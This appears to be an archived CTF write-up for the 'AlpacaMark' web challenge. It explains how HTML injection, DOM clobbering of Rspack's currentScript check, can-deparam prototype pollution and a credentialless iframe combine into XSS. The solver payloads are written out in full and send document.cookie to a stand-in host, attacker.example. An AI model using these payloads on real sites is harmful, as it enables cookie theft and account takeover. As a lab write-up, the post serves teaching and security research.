@@ -1,0 +1,832 @@
+<!-- 来源：https://blog.arkark.dev/2025/05/30/alpaca-mark ｜ 抓取：2026-10-14 13:57 ｜ 发布：2025-05-30 -->
+# AlpacaMark: DOM Clobbering with Prototype Pollution and iframe's credentialless Trick | XS-Spin Blog
+
+> 赛事：arkark/alpaca-mark ｜ 方向：web ｜ 原文：https://blog.arkark.dev/2025/05/30/alpaca-mark
+> 发布日期：2025-05-30 ｜ 抓取日期：2026-10-14
+> 用途：本机离线查阅（`kb search --kind ctfwp`）。**版权归原作者**，不外发、不再分发。
+
+This is a writeup for AlpacaMark, a challenge I created for AlpacaHack Round 11 (Web). Due to an unintended solution, I released a revised version called "AlpacaMark Revenge" after the CTF.
+
+Result:
+
+Congratulations to icesfont for the first blood!
+
+Keywords:
+
+DOM Clobbering
+
+Prototype Pollution
+
+iframe's credentialless attribute
+
+Links:
+
+Challenge Link: https://alpacahack.com/challenges/alpaca-mark-revenge
+
+Challenge Source / Solver: https://github.com/arkark/my-ctf-challenges/tree/main/challenges/202505_AlpacaHack_Round_11/web/alpaca-mark-revenge
+
+## Overview
+
+The goal of this client-side challenge is to achieve XSS.
+
+The server-side code is quite simple:
+
+```javascript
+const
+ app 
+=
+ 
+express
+(
+)
+;
+app
+ 
+.
+use
+(
+express
+.
+static
+(
+"dist"
+)
+)
+ 
+.
+set
+(
+"view engine"
+,
+ 
+"ejs"
+)
+ 
+.
+set
+(
+"views"
+,
+ 
+"server/views"
+)
+;
+app
+.
+get
+(
+"/"
+,
+ 
+(
+req
+,
+ res
+)
+ 
+=>
+ 
+{
+ 
+const
+ nonce 
+=
+ crypto
+.
+randomBytes
+(
+16
+)
+.
+toString
+(
+"base64"
+)
+;
+ res
+.
+setHeader
+(
+ 
+"Content-Security-Policy"
+,
+ 
+`
+script-src 'strict-dynamic' 'nonce-
+${
+nonce
+}
+'; default-src 'self'; base-uri 'none'
+`
+ 
+)
+;
+ 
+const
+ markdown 
+=
+ req
+.
+query
+.
+markdown
+?.
+slice
+(
+0
+,
+ 
+512
+)
+ 
+??
+ 
+DEFAULT_MARKDOWN
+;
+ 
+if
+ 
+(
+/
+<script
+/
+i
+.
+test
+(
+markdown
+)
+)
+ 
+{
+ 
+return
+ res
+.
+status
+(
+400
+)
+.
+send
+(
+":("
+)
+;
+ 
+}
+ res
+.
+render
+(
+"index"
+,
+ 
+{
+ nonce
+,
+ markdown
+,
+ 
+}
+)
+;
+}
+)
+;
+app
+.
+listen
+(
+3000
+)
+;
+```
+
+The application uses EJS, and the markdown parameter is inserted without escaping, leading to an obvious HTML injection vulnerability:
+
+```html
+<
+textarea
+ 
+name
+=
+"
+markdown
+"
+ 
+required
+>
+<%- markdown %>
+</
+textarea
+>
+```
+
+However, there's the following CSP:
+
+```text
+script-src 'strict-dynamic' 'nonce-${nonce}'; default-src 'self'; base-uri 'none'
+```
+
+Client-side static files (JavaScript/CSS) are bundled using Rspack :
+
+```javascript
+import
+ 
+{
+ defineConfig 
+}
+ 
+from
+ 
+"@rspack/cli"
+;
+export
+ 
+default
+ 
+defineConfig
+(
+{
+ 
+entry
+:
+ 
+{
+ 
+main
+:
+ 
+"./client/index.js"
+,
+ 
+}
+,
+ 
+experiments
+:
+ 
+{
+ 
+css
+:
+ 
+true
+,
+ 
+}
+,
+ 
+devtool
+:
+ 
+false
+,
+}
+)
+;
+```
+
+The client-side JavaScript uses can-deparam . This library has a known Prototype Pollution vulnerability, which will be key to our exploit:
+
+https://github.com/BlackFan/client-side-prototype-pollution/blob/master/pp/canjs-deparam.md
+
+```javascript
+const
+ markdown 
+=
+ 
+localStorage
+.
+getItem
+(
+"markdown"
+)
+ 
+??
+ 
+(
+await
+ 
+import
+(
+"can-deparam"
+)
+.
+then
+(
+ 
+(
+{
+ 
+default
+:
+ deparam 
+}
+)
+ 
+=>
+ 
+deparam
+(
+location
+.
+search
+.
+slice
+(
+1
+)
+)
+.
+markdown
+ 
+??
+ 
+""
+ 
+)
+)
+;
+localStorage
+.
+setItem
+(
+"markdown"
+,
+ markdown
+)
+;
+```
+
+## Solution
+
+### Step 1: DOM Clobbering with Prototype Pollution
+
+Vulnerabilities related to DOM Clobbering gadgets have recently been reported in several libraries. Examples include:
+
+Vite: https://github.com/vitejs/vite/security/advisories/GHSA-64vr-g452-qvp3
+
+Webpack: https://github.com/webpack/webpack/security/advisories/GHSA-4vvj-4cpr-p986
+
+Rollup: https://github.com/rollup/rollup/security/advisories/GHSA-gcx4-mw62-g8wm
+
+Rspack: https://github.com/web-infra-dev/rspack/security/advisories/GHSA-84jw-g43v-8gjm
+
+Rspack, used in this challenge, is one such library.
+
+The reporter of the above CVEs has created a repository collecting DOM Clobbering gadgets:
+
+https://github.com/jackfromeast/dom-clobbering-collection
+
+In Rspack, when using dynamic imports, scripts are loaded from URLs based on document.currentScript.src :
+
+```javascript
+if
+ 
+(
+document
+.
+currentScript
+)
+ scriptUrl 
+=
+ 
+document
+.
+currentScript
+.
+src
+;
+```
+
+However, if you could inject HTML like the following, it would allow arbitrary script loading, leading to XSS:
+
+```html
+<
+img
+ 
+name
+=
+"
+currentScript
+"
+ 
+src
+=
+"
+https://attacker.example/
+"
+ 
+/>
+```
+
+To mitigate this DOM Clobbering attack, the following check was added:
+
+```javascript
+if
+ 
+(
+document
+.
+currentScript
+ 
+&&
+ 
+document
+.
+currentScript
+.
+tagName
+.
+toUpperCase
+(
+)
+ 
+===
+ 
+'SCRIPT'
+)
+ scriptUrl 
+=
+ 
+document
+.
+currentScript
+.
+src
+;
+```
+
+This challenge uses Rspack version 1.3.9, which includes this fix.
+
+Can this DOM Clobbering countermeasure be bypassed?
+
+Yes, it can be bypassed if a Prototype Pollution vulnerability exists!
+
+Specifically, you can bypass it by injecting HTML like this:
+
+```html
+<
+iframe
+ 
+name
+=
+currentScript
+ 
+srcdoc
+=
+"
+<script>
+// Prototype Pollution
+({}).__proto__.tagName = 'SCRIPT';
+({}).__proto__.src = 'https://attacker.example/';
+</script>
+"
+>
+</
+iframe
+>
+```
+
+In this case, document.currentScript.tagName will evaluate to "SCRIPT" .
+
+In practice, you need to wait for the iframe's content to render. This can be achieved by delaying the main script execution until the iframe's content is rendered, for example, by using multiple <link rel=stylesheet> tags to block rendering:
+
+```html
+<
+iframe
+ 
+name
+=
+currentScript
+ 
+srcdoc
+=
+"
+<script>
+({}).__proto__.tagName = 'SCRIPT';
+({}).__proto__.src = 'https://attacker.example/';
+</script>
+"
+>
+</
+iframe
+>
+<
+link
+ 
+rel
+=
+stylesheet
+ 
+href
+=
+/0
+>
+<
+link
+ 
+rel
+=
+stylesheet
+ 
+href
+=
+/1
+>
+<
+link
+ 
+rel
+=
+stylesheet
+ 
+href
+=
+/2
+>
+<
+link
+ 
+rel
+=
+stylesheet
+ 
+href
+=
+/3
+>
+<
+link
+ 
+rel
+=
+stylesheet
+ 
+href
+=
+/4
+>
+<
+link
+ 
+rel
+=
+stylesheet
+ 
+href
+=
+/5
+>
+<
+link
+ 
+rel
+=
+stylesheet
+ 
+href
+=
+/6
+>
+```
+
+### Step 2: iframe's credentialless Trick
+
+Considering Step 1, you might think that reporting a URL like the one below would achieve XSS:
+
+```javascript
+const
+ 
+CONNECTBACK_URL
+ 
+=
+ 
+"https://attacker.example"
+;
+const
+ markdown 
+=
+ 
+`
+</textarea>
+<iframe name=currentScript src="/?__proto__[tagName]=SCRIPT&__proto__[src]=data:,location='
+${
+CONNECTBACK_URL
+}
+/'%2bdocument.cookie//"></iframe>
+<link rel=stylesheet href=/0>
+<link rel=stylesheet href=/1>
+<link rel=stylesheet href=/2>
+<link rel=stylesheet href=/3>
+<link rel=stylesheet href=/4>
+<link rel=stylesheet href=/5>
+<link rel=stylesheet href=/6>
+<textarea>
+`
+.
+trim
+(
+)
+;
+const
+ url 
+=
+ 
+`
+http://alpaca-mark:3000?
+${
+new
+ 
+URLSearchParams
+(
+{
+ markdown 
+}
+)
+}
+`
+;
+console
+.
+log
+(
+url
+)
+;
+// Report this URL to the admin bot.
+```
+
+However, there's another hurdle in this challenge.
+
+```javascript
+const
+ markdown 
+=
+ 
+localStorage
+.
+getItem
+(
+"markdown"
+)
+ 
+??
+ 
+(
+await
+ 
+import
+(
+"can-deparam"
+)
+.
+then
+(
+ 
+(
+{
+ 
+default
+:
+ deparam 
+}
+)
+ 
+=>
+ 
+deparam
+(
+location
+.
+search
+.
+slice
+(
+1
+)
+)
+.
+markdown
+ 
+??
+ 
+""
+ 
+)
+)
+;
+localStorage
+.
+setItem
+(
+"markdown"
+,
+ markdown
+)
+;
+```
+
+This web service behaves as follows:
+
+On the first visit: Parses the URL query using the can-deparam library. Retrieves the value of the markdown query parameter. Saves it to localStorage .
+
+Parses the URL query using the can-deparam library.
+
+Retrieves the value of the markdown query parameter.
+
+Saves it to localStorage .
+
+On subsequent visits: Retrieves the markdown value from localStorage .
+
+Retrieves the markdown value from localStorage .
+
+Since can-deparam is not used on subsequent visits, Prototype Pollution won't occur. This means that with the DOM Clobbering payload above, properties cannot be polluted inside the iframe.
+
+Is there a way to enable Prototype Pollution inside the iframe?
+
+Yes, the iframe's credentialless attribute comes to the rescue! This attribute isolates the iframe's localStorage from the parent document's localStorage .
+
+HTMLIFrameElement: credentialless property
+
+Those contexts do not have access to their network, cookies and storage data associated with their origin. Instead, they use new ones , local to the top-level document lifetime.
+
+Those contexts do not have access to their network, cookies and storage data associated with their origin. Instead, they use new ones , local to the top-level document lifetime.
+
+Source: https://developer.mozilla.org/en-US/docs/Web/API/HTMLIFrameElement/credentialless
+
+I tested the behavior in Chrome:
+
+In the credentialless iframe ifr2 , localStorage.getItem("test") is null .
+
+Therefore, by adding the credentialless attribute to the iframe, the attack becomes successful!
+
+```javascript
+const
+ 
+CONNECTBACK_URL
+ 
+=
+ 
+"https://attacker.example"
+;
+const
+ markdown 
+=
+ 
+`
+</textarea>
+<iframe name=currentScript src="/?__proto__[tagName]=SCRIPT&__proto__[src]=data:,location='
+${
+CONNECTBACK_URL
+}
+/'%2bdocument.cookie//" credentialless></iframe>
+<link rel=stylesheet href=/0>
+<link rel=stylesheet href=/1>
+<link rel=stylesheet href=/2>
+<link rel=stylesheet href=/3>
+<link rel=stylesheet href=/4>
+<link rel=stylesheet href=/5>
+<link rel=stylesheet href=/6>
+<textarea>
+`
+.
+trim
+(
+)
+;
+const
+ url 
+=
+ 
+`
+http://alpaca-mark:3000?
+${
+new
+ 
+URLSearchParams
+(
+{
+ markdown 
+}
+)
+}
+`
+;
+console
+.
+log
+(
+url
+)
+;
+// Report this URL to the admin bot.
+```
+
+## Solver
+
+My entire solver can be found here:
+
+https://github.com/arkark/my-ctf-challenges/blob/main/challenges/202505_AlpacaHack_Round_11/web/alpaca-mark-revenge/solution/index.js
